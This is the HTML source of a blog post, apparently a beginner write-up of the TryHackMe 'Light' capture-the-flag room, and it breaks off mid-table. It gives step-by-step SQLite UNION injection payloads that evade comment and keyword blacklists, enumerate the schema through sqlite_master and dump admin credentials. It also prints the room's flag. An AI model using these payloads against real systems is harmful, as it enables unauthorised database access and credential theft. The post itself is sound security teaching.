@@ -1,0 +1,1142 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>TryHackMe Light: SQLite Injection Past a Keyword Blacklist — AryterLog</title>
+
+  <!-- PWA -->
+  <link rel="manifest" href="../../manifest.json">
+  <meta name="theme-color" content="#080b10">
+  <link rel="icon" href="../../icons/favicon-32.png" sizes="32x32" type="image/png">
+  <link rel="apple-touch-icon" href="../../icons/apple-touch-icon.png">
+  <meta name="description" content="A beginner-friendly walkthrough of the TryHackMe Light room, covering error-based SQLite recon over netcat, mixed-case keyword evasion, quote balancing to replace blocked comment markers, schema mapping through sqlite_master, and the wide column dump that exposed the flag.">
+  <link rel="canonical" href="https://giriaryan694-a11y.github.io/AryterLog/posts/light-sqlite-injection-writeup/">
+
+  <!-- Open Graph -->
+  <meta property="og:type" content="article">
+  <meta property="og:title" content="TryHackMe Light: SQLite Injection Past a Keyword Blacklist">
+  <meta property="og:description" content="A beginner-friendly walkthrough of the TryHackMe Light room, covering error-based SQLite recon over netcat, mixed-case keyword evasion, quote balancing to replace blocked comment markers, schema mapping through sqlite_master, and the wide column dump that exposed the flag.">
+  <meta property="og:url" content="https://giriaryan694-a11y.github.io/AryterLog/posts/light-sqlite-injection-writeup/">
+  <meta property="og:site_name" content="AryterLog">
+  <meta property="article:published_time" content="2026-01-12T00:00:00.000Z">
+  <meta property="article:tag" content="ctf">
+  <meta property="article:tag" content="web-security">
+  <meta property="article:tag" content="attack-techniques">
+
+  <!-- Twitter Card -->
+  <meta name="twitter:card" content="summary">
+  <meta name="twitter:title" content="TryHackMe Light: SQLite Injection Past a Keyword Blacklist">
+  <meta name="twitter:description" content="A beginner-friendly walkthrough of the TryHackMe Light room, covering error-based SQLite recon over netcat, mixed-case keyword evasion, quote balancing to replace blocked comment markers, schema mapping through sqlite_master, and the wide column dump that exposed the flag.">
+
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","headline":"TryHackMe Light: SQLite Injection Past a Keyword Blacklist","description":"A beginner-friendly walkthrough of the TryHackMe Light room, covering error-based SQLite recon over netcat, mixed-case keyword evasion, quote balancing to replace blocked comment markers, schema mapping through sqlite_master, and the wide column dump that exposed the flag.","datePublished":"2026-01-12T00:00:00.000Z","author":{"@type":"Person","name":"Aryan Giri"},"publisher":{"@type":"Organization","name":"AryterLog"},"mainEntityOfPage":"https://giriaryan694-a11y.github.io/AryterLog/posts/light-sqlite-injection-writeup/","keywords":"ctf, web-security, attack-techniques"}</script>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@300;400;500;600;700&family=Fira+Code:wght@300;400;500;600&family=Bebas+Neue&display=swap" rel="stylesheet">
+
+  <style>
+    :root {
+      --bg:#080b10;
+      --surface:#0d1117;
+      --surface2:#111820;
+      --surface3:#161d27;
+      --text:#d0dbe8;
+      --text2:#7a8a9a;
+      --accent:#00ff88;
+      --accent2:#0ea5e9;
+      --danger:#ff4560;
+      --border:#1e2a38;
+      --border2:#2a3848;
+      --code-bg:#0a0f16;
+      --glow:rgba(0,255,136,0.08);
+      --glow2:rgba(0,255,136,0.18);
+    }
+
+    .light {
+      --bg:#f5f7fa;
+      --surface:#ffffff;
+      --surface2:#f0f4f8;
+      --surface3:#e8eef5;
+      --text:#111827;
+      --text2:#6b7280;
+      --accent:#059669;
+      --accent2:#0284c7;
+      --danger:#dc2626;
+      --border:#e2e8f0;
+      --border2:#cbd5e1;
+      --code-bg:#f1f5f9;
+      --glow:rgba(5,150,105,0.07);
+      --glow2:rgba(5,150,105,0.14);
+    }
+
+    .eye-saver {
+      --bg:#12100a;
+      --surface:#1a1608;
+      --surface2:#211c0c;
+      --surface3:#282210;
+      --text:#e8d8b0;
+      --text2:#9a8860;
+      --accent:#f5c542;
+      --accent2:#e08030;
+      --danger:#e05050;
+      --border:#302810;
+      --border2:#3d3418;
+      --code-bg:#0f0d06;
+      --glow:rgba(245,197,66,0.08);
+      --glow2:rgba(245,197,66,0.18);
+    }
+
+    *,*::before,*::after {
+      box-sizing:border-box;
+      margin:0;
+      padding:0;
+    }
+
+    html {
+      scroll-behavior:smooth;
+    }
+
+    body {
+      font-family:'Fira Code',monospace;
+      background:var(--bg);
+      color:var(--text);
+      min-height:100vh;
+      overflow-x:hidden;
+      transition:background 0.4s,color 0.4s;
+    }
+
+    body::before {
+      content:'';
+      position:fixed;
+      inset:0;
+      pointer-events:none;
+      z-index:0;
+      background-image:
+        linear-gradient(var(--border) 1px,transparent 1px),
+        linear-gradient(90deg,var(--border) 1px,transparent 1px);
+      background-size:44px 44px;
+      opacity:0.25;
+    }
+
+    header {
+      position:sticky;
+      top:0;
+      z-index:200;
+      background:rgba(8,11,16,0.86);
+      backdrop-filter:blur(16px);
+      border-bottom:1px solid var(--border);
+      display:flex;
+      align-items:center;
+      justify-content:space-between;
+      padding:0 22px;
+      height:56px;
+      gap:12px;
+    }
+
+    .light header {
+      background:rgba(245,247,250,0.9);
+    }
+
+    .eye-saver header {
+      background:rgba(18,16,10,0.9);
+    }
+
+    header::after {
+      content:'';
+      position:absolute;
+      bottom:-1px;
+      left:8%;
+      right:8%;
+      height:1px;
+      background:linear-gradient(
+        90deg,
+        transparent,
+        var(--accent),
+        transparent
+      );
+      opacity:0.35;
+    }
+
+    .header-left {
+      display:flex;
+      align-items:center;
+      gap:12px;
+      flex-shrink:0;
+    }
+
+    .logo {
+      font-family:'Bebas Neue',sans-serif;
+      font-size:24px;
+      font-weight:400;
+      letter-spacing:3px;
+      color:var(--text);
+      text-decoration:none;
+      white-space:nowrap;
+      flex-shrink:0;
+      line-height:1;
+      transition:color 0.2s;
+    }
+
+    .logo .lo-a {
+      color:var(--accent);
+    }
+
+    .logo:hover .lo-a {
+      text-shadow:0 0 14px var(--accent);
+    }
+
+    .back-link {
+      display:inline-flex;
+      align-items:center;
+      gap:6px;
+      background:transparent;
+      border:1px solid var(--border2);
+      color:var(--text2);
+      padding:6px 12px;
+      border-radius:6px;
+      cursor:pointer;
+      transition:all 0.2s;
+      font-family:'Fira Code',monospace;
+      font-size:11px;
+      text-decoration:none;
+    }
+
+    .back-link:hover {
+      border-color:var(--accent);
+      color:var(--accent);
+      background:var(--glow);
+    }
+
+    #theme-btn {
+      background:transparent;
+      border:1px solid var(--border2);
+      padding:5px 11px;
+      cursor:pointer;
+      color:var(--text2);
+      border-radius:6px;
+      transition:all 0.2s;
+      font-family:'Fira Code',monospace;
+      font-size:11px;
+      display:inline-flex;
+      align-items:center;
+      gap:6px;
+      white-space:nowrap;
+    }
+
+    #theme-btn:hover {
+      border-color:var(--accent);
+      color:var(--accent);
+      background:var(--glow);
+    }
+
+    @keyframes popSpin {
+      0% {
+        transform:scale(0.4) rotate(-60deg);
+        opacity:0;
+      }
+      70% {
+        transform:scale(1.15) rotate(5deg);
+      }
+      100% {
+        transform:scale(1) rotate(0deg);
+        opacity:1;
+      }
+    }
+
+    .emoji {
+      display:inline-block;
+    }
+
+    /* Wide desktop canvas, with mobile gutters controlled separately. */
+    main {
+      width:min(1320px,calc(100% - 64px));
+      max-width:none;
+      margin:0 auto;
+      padding:34px 0 72px;
+      position:relative;
+      z-index:1;
+    }
+
+    .back-btn {
+      display:inline-flex;
+      align-items:center;
+      gap:7px;
+      margin-bottom:20px;
+      background:var(--surface);
+      border:1px solid var(--border2);
+      color:var(--text2);
+      padding:7px 13px;
+      border-radius:6px;
+      font-family:'Fira Code',monospace;
+      font-size:11px;
+      cursor:pointer;
+      transition:all 0.2s;
+      text-decoration:none;
+    }
+
+    .back-btn:hover {
+      border-color:var(--accent);
+      color:var(--accent);
+      background:var(--glow);
+    }
+
+    .post-content {
+      background:var(--surface);
+      border:1px solid var(--border);
+      border-radius:12px;
+      padding:clamp(28px,3.15vw,52px);
+      position:relative;
+      overflow:hidden;
+    }
+
+    .post-content::before {
+      content:'';
+      position:absolute;
+      top:0;
+      left:0;
+      right:0;
+      height:2px;
+      background:linear-gradient(
+        90deg,
+        var(--accent),
+        var(--accent2),
+        transparent
+      );
+      border-radius:12px 12px 0 0;
+    }
+
+    .post-content * {
+      max-width:100%;
+    }
+
+    h1 {
+      font-family:'Space Grotesk',sans-serif;
+      font-size:clamp(19px,4vw,26px);
+      font-weight:700;
+      color:var(--text);
+      margin-bottom:8px;
+      line-height:1.25;
+      word-break:break-word;
+    }
+
+    .post-header-meta {
+      font-family:'Fira Code',monospace;
+      font-size:11px;
+      color:var(--text2);
+      padding-bottom:18px;
+      margin-bottom:22px;
+      border-bottom:1px solid var(--border);
+      display:flex;
+      gap:8px;
+      flex-wrap:wrap;
+      align-items:center;
+    }
+
+    .card-cat-chip {
+      display:inline-flex;
+      align-items:center;
+      padding:1px 7px;
+      border-radius:3px;
+      border:1px solid var(--border2);
+      background:var(--surface2);
+      color:var(--text2);
+      font-size:9px;
+      font-family:'Fira Code',monospace;
+      font-weight:500;
+      letter-spacing:0.4px;
+    }
+
+    h2,h3 {
+      font-family:'Space Grotesk',sans-serif;
+      font-weight:600;
+      color:var(--text);
+      margin:26px 0 10px;
+      word-break:break-word;
+    }
+
+    h2 {
+      font-size:19px;
+    }
+
+    h3 {
+      font-size:15px;
+      color:var(--accent);
+    }
+
+    p {
+      font-size:14px;
+      line-height:1.8;
+      margin-bottom:14px;
+      color:var(--text);
+    }
+
+    ul,ol {
+      padding-left:20px;
+      margin-bottom:14px;
+      font-size:14px;
+      line-height:1.8;
+    }
+
+    li {
+      margin-bottom:4px;
+    }
+
+    a {
+      color:var(--accent);
+      word-break:break-all;
+      overflow-wrap:break-word;
+      transition:opacity 0.2s;
+    }
+
+    a:hover {
+      opacity:0.75;
+    }
+
+    .post-content a {
+      text-decoration:underline;
+      text-underline-offset:3px;
+    }
+
+    code {
+      background:var(--code-bg);
+      border:1px solid var(--border);
+      padding:2px 6px;
+      border-radius:4px;
+      font-family:'Fira Code',monospace;
+      font-size:0.85em;
+      color:var(--accent);
+      word-break:break-all;
+      overflow-wrap:break-word;
+    }
+
+    pre {
+      background:var(--code-bg);
+      border:1px solid var(--border);
+      padding:18px;
+      border-radius:8px;
+      max-width:100%;
+      overflow:hidden;
+      position:relative;
+      margin-bottom:14px;
+    }
+
+    pre::before {
+      content:'';
+      position:absolute;
+      top:0;
+      left:0;
+      right:0;
+      height:2px;
+      background:linear-gradient(
+        90deg,
+        var(--accent),
+        var(--accent2),
+        transparent
+      );
+      opacity:0.5;
+      border-radius:8px 8px 0 0;
+    }
+
+    pre code {
+      background:transparent;
+      border:none;
+      padding:0 60px 0 0;
+      word-break:normal;
+      overflow-wrap:normal;
+      white-space:pre;
+      display:block;
+      overflow-x:auto;
+      -webkit-overflow-scrolling:touch;
+      font-size:13px;
+      line-height:1.65;
+      color:var(--text);
+    }
+
+    blockquote {
+      border-left:2px solid var(--accent);
+      margin:14px 0;
+      padding:10px 16px;
+      background:var(--glow);
+      border-radius:0 6px 6px 0;
+      font-style:italic;
+      color:var(--text2);
+    }
+
+    table {
+      width:100%;
+      border-collapse:collapse;
+      display:block;
+      overflow-x:auto;
+      -webkit-overflow-scrolling:touch;
+      font-size:13px;
+      margin-bottom:14px;
+    }
+
+    th,td {
+      border:1px solid var(--border);
+      padding:8px 12px;
+      text-align:left;
+      white-space:nowrap;
+    }
+
+    th {
+      background:var(--surface2);
+      color:var(--accent);
+      font-weight:600;
+    }
+
+    img {
+      max-width:100%;
+      height:auto;
+      border-radius:8px;
+      display:block;
+      margin:14px 0;
+    }
+
+    /* Readable prose width inside the wider article canvas. Code, tables and
+       images can use the available width instead of forcing narrow wrapping. */
+    .post-content > p,
+    .post-content > ul,
+    .post-content > ol,
+    .post-content > blockquote {
+      max-width:104ch;
+      font-size:clamp(14px,0.92vw,15px);
+      line-height:1.9;
+    }
+
+    .post-content > h1,
+    .post-content > h2,
+    .post-content > h3 {
+      max-width:82ch;
+      line-height:1.4;
+    }
+
+    .post-content > :nth-child(3) {
+      margin-top:0;
+    }
+
+    /* Scroll-triggered reveal. Opacity changes do not remove layout space, so
+       the article stays stable while sections enter and leave the viewport. */
+    .post-content .scroll-reveal {
+      opacity:0;
+      transform:translate3d(0,16px,0);
+      transition:
+        opacity 440ms ease,
+        transform 520ms cubic-bezier(0.2,0.7,0.2,1);
+    }
+
+    .post-content .scroll-reveal.is-visible {
+      opacity:1;
+      transform:translate3d(0,0,0);
+      transition-delay:var(--reveal-delay,0ms);
+    }
+
+    @media (min-width:1500px) {
+      main {
+        width:min(1380px,calc(100% - 72px));
+      }
+
+      .post-content {
+        padding:52px 58px;
+      }
+    }
+
+    .copy-btn {
+      position:absolute;
+      top:9px;
+      right:9px;
+      padding:3px 8px;
+      font-size:10px;
+      font-family:'Fira Code',monospace;
+      font-weight:500;
+      background:var(--surface2);
+      border:1px solid var(--border2);
+      color:var(--text2);
+      border-radius:4px;
+      cursor:pointer;
+      transition:all 0.2s;
+      opacity:0;
+      letter-spacing:0.3px;
+    }
+
+    pre:hover .copy-btn {
+      opacity:1;
+    }
+
+    .copy-btn:hover {
+      border-color:var(--accent);
+      color:var(--accent);
+      background:var(--glow);
+    }
+
+    .copy-btn.copied {
+      border-color:var(--accent);
+      color:var(--accent);
+      opacity:1;
+    }
+
+    footer {
+      text-align:center;
+      padding:22px 16px;
+      color:var(--text2);
+      font-family:'Fira Code',monospace;
+      font-size:11px;
+      border-top:1px solid var(--border);
+      position:relative;
+      z-index:1;
+    }
+
+    .f-accent {
+      color:var(--accent);
+    }
+
+    footer a {
+      color:var(--accent);
+      text-decoration:none;
+    }
+
+    footer a:hover {
+      opacity:0.75;
+    }
+
+    @media(max-width:768px) {
+      main {
+        width:calc(100% - 32px);
+        padding:24px 0 48px;
+      }
+
+      .post-content {
+        padding:24px 22px;
+      }
+
+      .post-content > p,
+      .post-content > ul,
+      .post-content > ol,
+      .post-content > blockquote {
+        max-width:100%;
+        font-size:14px;
+        line-height:1.85;
+      }
+    }
+
+    @media(max-width:480px) {
+      header {
+        padding:0 13px;
+        height:50px;
+      }
+
+      .logo {
+        font-size:21px;
+        letter-spacing:2px;
+      }
+
+      main {
+        width:calc(100% - 26px);
+        padding:20px 0 44px;
+      }
+
+      .post-content {
+        padding:20px 14px;
+      }
+
+      .post-content > p,
+      .post-content > ul,
+      .post-content > ol,
+      .post-content > blockquote {
+        font-size:14px;
+        line-height:1.8;
+      }
+
+      .post-content .scroll-reveal {
+        transform:translate3d(0,10px,0);
+        transition-duration:360ms;
+      }
+
+      pre {
+        padding:13px;
+      }
+    }
+
+    @media(prefers-reduced-motion:reduce) {
+      html {
+        scroll-behavior:auto;
+      }
+
+      .post-content .scroll-reveal,
+      .post-content .scroll-reveal.is-visible {
+        opacity:1!important;
+        transform:none!important;
+        transition:none!important;
+      }
+    }
+
+    @media print {
+      main {
+        width:100%;
+        max-width:none;
+        padding:0;
+      }
+
+      .post-content .scroll-reveal,
+      .post-content .scroll-reveal.is-visible {
+        opacity:1!important;
+        transform:none!important;
+        transition:none!important;
+      }
+    }
+  </style>
+</head>
+<body>
+  <header>
+    <div class="header-left">
+      <a href="../../index.html" class="logo">Aryter<span class="lo-a">Log</span></a>
+    </div>
+
+    <button id="theme-btn" aria-label="Cycle Theme">
+      <span class="emoji" id="theme-emoji">🌙</span>
+      <span id="theme-label">Dark</span>
+    </button>
+  </header>
+
+  <main>
+    <a href="../../index.html#post-light-sqlite-injection-writeup" class="back-btn">← Back to Blog</a>
+
+    <article class="post-content">
+      <h1>TryHackMe Light: SQLite Injection Past a Keyword Blacklist</h1>
+
+      <div class="post-header-meta">
+        <span>📅 Published 01-12-2026</span>
+        <span>·</span><span class="card-cat-chip">ctf</span><span class="card-cat-chip">web-security</span><span class="card-cat-chip">attack-techniques</span>
+      </div>
+
+      <p>Written By Aryan Giri</p>
+<h1>TryHackMe Light: SQLite Injection Past a Keyword Blacklist</h1>
+<p>Light is a short TryHackMe challenge that hides a complete SQL injection chain behind one prompt: type a username, get a password. There is no web page, no URL parameter, and no HTTP request, so the whole attack happens inside a netcat session.</p>
+<table>
+<thead>
+<tr>
+<th>Field</th>
+<th>Detail</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Room</td>
+<td><a href="https://tryhackme.com/room/lightroom">https://tryhackme.com/room/lightroom</a></td>
+</tr>
+<tr>
+<td>Difficulty</td>
+<td>Easy, roughly 60 minutes</td>
+</tr>
+<tr>
+<td>Structure</td>
+<td>One task, one deployable machine, three questions</td>
+</tr>
+<tr>
+<td>Service</td>
+<td>Custom &quot;Light database&quot; app on TCP 1337</td>
+</tr>
+<tr>
+<td>Backend</td>
+<td>SQLite</td>
+</tr>
+<tr>
+<td>Skills</td>
+<td>Error-based recon, UNION injection, blacklist evasion, schema enumeration</td>
+</tr>
+<tr>
+<td>Flag</td>
+<td><code>THM{SQLit3_InJ3cTion_is_SimplE_nO?}</code></td>
+</tr>
+</tbody></table>
+<h2>What the room asks for</h2>
+<p>The room text is short:</p>
+<blockquote>
+<p>I am working on a database application called Light! Would you like to try it out? If so, the application is running on port 1337. You can connect to it using <code>nc MACHINE_IP 1337</code>. You can use the username <code>smokey</code> in order to get started.</p>
+<p>Note: Please allow the service 2-3 minutes to fully start before connecting to it.</p>
+</blockquote>
+<p>Three questions follow:</p>
+<ol>
+<li>What is the admin username?</li>
+<li>What is the password to the username mentioned in question 1?</li>
+<li>What is the flag?</li>
+</ol>
+<p>All three answers come out of the same injection point. No shell, no privilege escalation, no pivoting.</p>
+<p>Connect with <code>rlwrap</code> so you get line editing and command history instead of fighting a raw socket:</p>
+<pre><code class="language-bash">rlwrap nc 10.48.146.38 1337
+</code></pre>
+<pre><code class="language-text">Welcome to the Light database!
+Please enter your username: smokey
+Password: vYQ5ngPpw8AdUmL
+</code></pre>
+<p>Two things to note before touching anything. The service prints whatever the query returns, and the label <code>Password:</code> is hardcoded. Later that same label will print table names and a schema definition. Also, unknown users return <code>Username not found.</code>, which gives us a clean oracle for &quot;did my injected branch match anything&quot;.</p>
+<hr>
+<h2>Step 1: Break the query with a single quote</h2>
+<p><strong>Payload</strong></p>
+<pre><code class="language-text">&#39;
+</code></pre>
+<p><strong>Output</strong></p>
+<pre><code class="language-text">Error: unrecognized token: &quot;&#39;&#39;&#39; LIMIT 30&quot;
+</code></pre>
+<p><strong>Why this payload</strong></p>
+<p>A single quote is the cheapest test for string-based SQL injection. If the app uses prepared statements, the quote is stored as data and nothing happens. If the app glues our text into a query string, the quote unbalances the statement and the database complains.</p>
+<p><strong>What the result tells us</strong></p>
+<p>Three separate facts leak from one line:</p>
+<ul>
+<li><code>unrecognized token</code> is SQLite&#39;s error wording. The backend is SQLite, not MySQL or PostgreSQL, which decides which catalog tables and functions we can use later.</li>
+<li>The fragment <code>&#39;&#39;&#39; LIMIT 30</code> is the tail of the real query. Reading it in order: the app&#39;s opening quote, our injected quote, the app&#39;s closing quote, then <code>LIMIT 30</code> appended by the application. SQLite reads two adjacent quotes inside a string as one escaped quote, so it keeps scanning, never finds the end of the string, and reports the leftover text.</li>
+<li>Raw database errors are returned to the client. That is an information disclosure bug on its own, and it is what makes the rest of this attack easy.</li>
+</ul>
+<p>We can now model the server-side statement:</p>
+<pre><code class="language-sql">SELECT password FROM usertable WHERE username = &#39;&lt;input&gt;&#39; LIMIT 30
+</code></pre>
+<p>The table name <code>usertable</code> is confirmed later by the schema dump. What matters now is the shape: one selected column, our input inside single quotes, and a trailing <code>&#39; LIMIT 30</code> that we do not control.</p>
+<hr>
+<h2>Step 2: Probe the filter with a comment</h2>
+<p>The textbook next move is to comment out the trailing <code>&#39; LIMIT 30</code> so it cannot break our syntax.</p>
+<p><strong>Payload</strong></p>
+<pre><code class="language-text">smokey&#39; uNiOn sElEcT name FROM sqlite_master --
+</code></pre>
+<p><strong>Output</strong></p>
+<pre><code class="language-text">For strange reasons I can&#39;t explain, any input containing /*, -- or, %0b is not allowed :)
+</code></pre>
+<p><strong>Explanation</strong></p>
+<p>The request never reaches SQLite. An input filter rejects it and kindly publishes its own blacklist:</p>
+<table>
+<thead>
+<tr>
+<th>Blocked</th>
+<th>Purpose it defeats</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>--</code></td>
+<td>Line comment</td>
+</tr>
+<tr>
+<td><code>/*</code></td>
+<td>Block comment</td>
+</tr>
+<tr>
+<td><code>%0b</code></td>
+<td>URL-encoded vertical tab, used to smuggle whitespace past naive filters</td>
+</tr>
+</tbody></table>
+<p>Both SQLite comment styles are gone. Notice what is not blocked: a later payload uses <code>LIKE &#39;%flag%&#39;</code> successfully, so <code>%</code> is fine in general. The filter matches literal substrings. It does not normalise input and it does not understand SQL.</p>
+<p>There is a second filter on this room, a keyword blacklist. It is not visible in this session because every payload below already uses mixed case, but it is easy to reproduce:</p>
+<pre><code class="language-text">Please enter your username: UNION
+Ahh there is a word in there I don&#39;t like :(
+Please enter your username: Union
+Username not found.
+</code></pre>
+<p>So the room defends itself with two blacklists: one for comment markers, one for exact-case keywords. Our injection must survive both and still leave the whole statement syntactically valid, because the app&#39;s trailing <code>&#39; LIMIT 30</code> is going to stay there no matter what.</p>
+<hr>
+<h2>Step 3: Bypass with case manipulation and quote balancing</h2>
+<p><strong>Payload</strong></p>
+<pre><code class="language-text">smokey&#39; uNiOn sElEcT name FROM sqlite_master WHERE &#39;1&#39;=&#39;1
+</code></pre>
+<p><strong>Query the server actually runs</strong></p>
+<pre><code class="language-sql">SELECT password FROM usertable WHERE username = &#39;smokey&#39;
+uNiOn sElEcT name FROM sqlite_master WHERE &#39;1&#39;=&#39;1&#39; LIMIT 30
+</code></pre>
+<p><strong>Output</strong></p>
+<pre><code class="language-text">Password: admintable
+</code></pre>
+<p>Three techniques are stacked here.</p>
+<h3>Case manipulation</h3>
+<p>SQL keywords are case-insensitive to the parser. <code>uNiOn sElEcT</code> executes exactly like <code>UNION SELECT</code>. The filter, however, compares strings literally, so it only recognises the uppercase spelling. Mixing case is free and it walks straight past that class of blacklist. This is why the keyword rejection message never appears in our log: the payloads were case-mixed from the start.</p>
+<h3>Quote balancing</h3>
+<p>This is the replacement for a comment. We cannot delete the server&#39;s closing quote, so we make it work for us. The payload ends with <code>&#39;1&#39;=&#39;1</code>, deliberately leaving one string literal open. The application then appends <code>&#39; LIMIT 30</code>, and its quote closes our literal:</p>
+<pre><code class="language-sql">WHERE &#39;1&#39;=&#39;1&#39; LIMIT 30
+</code></pre>
+<p><code>&#39;1&#39;=&#39;1&#39;</code> is a string comparison that is always true, so every row of the injected table is returned, and <code>LIMIT 30</code> now attaches legally to the compound query instead of causing a syntax error. Nothing was removed. The statement was balanced.</p>
+<p>We use <code>WHERE</code> because the injected <code>SELECT</code> has no condition yet and we need a clause to hang the open literal on. Once a <code>WHERE</code> exists, <code>AND &#39;1&#39;=&#39;1</code> does the same job, which is why later payloads end that way.</p>
+<p>A shorter variant also works on this room: end the payload with a lone quote, for example <code>smokey&#39; UnIon SeLeCt 1 &#39;</code>. SQLite accepts a string literal as a column alias, so <code>SELECT 1 &#39;&#39;</code> is valid and the trailing quote is absorbed as an empty alias.</p>
+<h3>UNION column count</h3>
+<p><code>UNION</code> stacks result sets, and both sides must return the same number of columns. The original query selects one column, so every injected <code>SELECT</code> here selects exactly one. Ask for two and SQLite tells you plainly:</p>
+<pre><code class="language-text">Error: SELECTs to the left and right of UNION do not have the same number of result columns
+</code></pre>
+<p>Keeping <code>smokey</code> at the front also keeps the first branch valid, which matters for reading results in Step 6.</p>
+<p>The value <code>admintable</code> is a table name printed under the <code>Password:</code> label. At this point we are reading arbitrary database content, not credentials.</p>
+<hr>
+<h2>Step 4: Map the database with sqlite_master</h2>
+<p><code>sqlite_master</code> is SQLite&#39;s built-in schema table. Every SQLite database has one, and it works as the index of the database: one row per table, index, view, and trigger.</p>
+<table>
+<thead>
+<tr>
+<th>Column</th>
+<th>Meaning</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>type</code></td>
+<td><code>table</code>, <code>index</code>, <code>view</code>, or <code>trigger</code></td>
+</tr>
+<tr>
+<td><code>name</code></td>
+<td>Object name</td>
+</tr>
+<tr>
+<td><code>tbl_name</code></td>
+<td>Table the object belongs to</td>
+</tr>
+<tr>
+<td><code>rootpage</code></td>
+<td>Internal B-tree page number</td>
+</tr>
+<tr>
+<td><code>sql</code></td>
+<td>The original <code>CREATE</code> statement</td>
+</tr>
+</tbody></table>
+<p>The <code>sql</code> column is the prize: it hands us the full column layout without guessing. This is the SQLite equivalent of MySQL&#39;s <code>information_schema</code> or PostgreSQL&#39;s <code>pg_catalog</code>.</p>
+<p>Step 3 already surfaced <code>admintable</code>. Now pull its definition.</p>
+<p><strong>Payload</strong></p>
+<pre><code class="language-text">smokey&#39; uNiOn sElEcT sql FROM sqlite_master WHERE name=&#39;admintable&#39; AND &#39;1&#39;=&#39;1
+</code></pre>
+<p><strong>Output</strong></p>
+<pre><code class="language-text">Password: CREATE TABLE admintable (
+                   id INTEGER PRIMARY KEY,
+                   username TEXT,
+                   password INTEGER)
+</code></pre>
+<p><strong>Explanation</strong></p>
+<p>We swapped <code>name</code> for <code>sql</code> and filtered to the table we care about. We now know the exact columns to target: <code>username</code> and <code>password</code>. The full database holds two tables, <code>usertable</code> for ordinary accounts such as <code>smokey</code>, and <code>admintable</code> for the interesting ones.</p>
+<p>Two details worth catching:</p>
+<ul>
+<li>Passwords are stored in plaintext, not hashed.</li>
+<li><code>password INTEGER</code> looks wrong for a value like <code>mamZtAuMlrsEy5bp6q17</code>. It is not a contradiction. SQLite uses type affinity and dynamic typing, so a column declared <code>INTEGER</code> still stores text as text when the value cannot be converted to a number. Declared types are not constraints.</li>
+</ul>
+<p>Useful variations: add <code>WHERE type=&#39;table&#39; AND &#39;1&#39;=&#39;1</code> to skip indexes, and use <code>sqlite_version()</code> to fingerprint the engine. SQLite has no <code>version()</code> function, so <code>Error: no such function: version</code> followed by a successful <code>sqlite_version()</code> is itself a reliable DBMS check.</p>
+<hr>
+<h2>Step 5: Enumerate users</h2>
+<p><strong>Payload</strong></p>
+<pre><code class="language-text">smokey&#39; uNiOn sElEcT username FROM admintable WHERE &#39;1&#39;=&#39;1
+</code></pre>
+<p><strong>Output</strong></p>
+<pre><code class="language-text">Password: TryHackMeAdmin
+</code></pre>
+<p>That answers question 1. Then a sanity check against the service itself:</p>
+<pre><code class="language-text">Please enter your username: TryHackMeAdmin
+Username not found.
+</code></pre>
+<p><strong>Explanation</strong></p>
+<p>The account exists in <code>admintable</code>, but the login lookup does not know it. The service authenticates against <code>usertable</code>, a different table from the one we are reading. Public walkthroughs of this room report the same credentials failing over SSH as well. Extracted credentials are not automatically valid credentials. Verify before assuming you have a login.</p>
+<hr>
+<h2>Step 6: Extract the password, then widen the query</h2>
+<p><strong>Targeted payload</strong></p>
+<pre><code class="language-text">smokey&#39; uNiOn sElEcT password FROM admintable WHERE username=&#39;TryHackMeAdmin&#39; AND &#39;1&#39;=&#39;1
+</code></pre>
+<pre><code class="language-text">Password: mamZtAuMlrsEy5bp6q17
+</code></pre>
+<p>That answers question 2, but it is not the flag. Next, check whether a dedicated flag table exists:</p>
+<pre><code class="language-text">smokey&#39; uNiOn sElEcT name FROM sqlite_master WHERE name LIKE &#39;%flag%&#39; AND &#39;1&#39;=&#39;1
+</code></pre>
+<pre><code class="language-text">Password: vYQ5ngPpw8AdUmL
+</code></pre>
+<p><strong>How to read this result</strong></p>
+<p>That value is <code>smokey</code>&#39;s password from the very first query. The original branch of the <code>UNION</code> always returns its row, so when the response is a value you have already seen, your injected branch matched nothing. No table name contains &quot;flag&quot;. Recognising this pattern stops you chasing a dead end.</p>
+<p>So widen the query instead of narrowing it. Drop the username filter and dump the column:</p>
+<pre><code class="language-text">smokey&#39; uNiOn sElEcT password FROM admintable WHERE &#39;1&#39;=&#39;1
+</code></pre>
+<pre><code class="language-text">Password: THM{SQLit3_InJ3cTion_is_SimplE_nO?}
+</code></pre>
+<p><strong>Why this worked</strong></p>
+<p><code>admintable</code> holds two rows: <code>TryHackMeAdmin</code> and a row literally named <code>flag</code>, whose password field stores the flag string. Filtering on the admin username could only ever return the decoy. The flag was never in a hidden table, it was in the next row of the table we were already reading.</p>
+<p>The general lesson: a single response line is a sample of the result set, not a census of it. Confirm the row count and pull everything at once rather than trusting one value.</p>
+<pre><code class="language-text">smokey&#39; uNiOn sElEcT COUNT(*) FROM admintable WHERE &#39;1&#39;=&#39;1
+smokey&#39; uNiOn sElEcT group_concat(username||&#39;:&#39;||password) FROM admintable WHERE &#39;1&#39;=&#39;1
+</code></pre>
+<p><code>group_concat()</code> collapses every row into one string, which defeats any output truncation and answers all three room questions in a single request. Note that you cannot page with <code>LIMIT 1 OFFSET 1</code> here, because the application appends its own <code>LIMIT 30</code> and two <code>LIMIT</code> clauses is a syntax error.</p>
+<hr>
+<h2>Payload reference</h2>
+<table>
+<thead>
+<tr>
+<th>Purpose</th>
+<th>Injected username</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Error probe</td>
+<td><code>&#39;</code></td>
+</tr>
+<tr>
+<td>Comment test, blocked</td>
+<td><code>smokey&#39; uNiOn sElEcT name FROM sqlite_master --</code></td>
+</tr>
+<tr>
+<td>Fingerprint engine</td>
+<td><code>smokey&#39; uNiOn sElEcT sqlite_version() WHERE &#39;1&#39;=&#39;1</code></td>
+</tr>
+<tr>
+<td>List tables</td>
+<td><code>smokey&#39; uNiOn sElEcT name FROM sqlite_master WHERE type=&#39;table&#39; AND &#39;1&#39;=&#39;1</code></td>
+</tr>
+<tr>
+<td>Read schema</td>
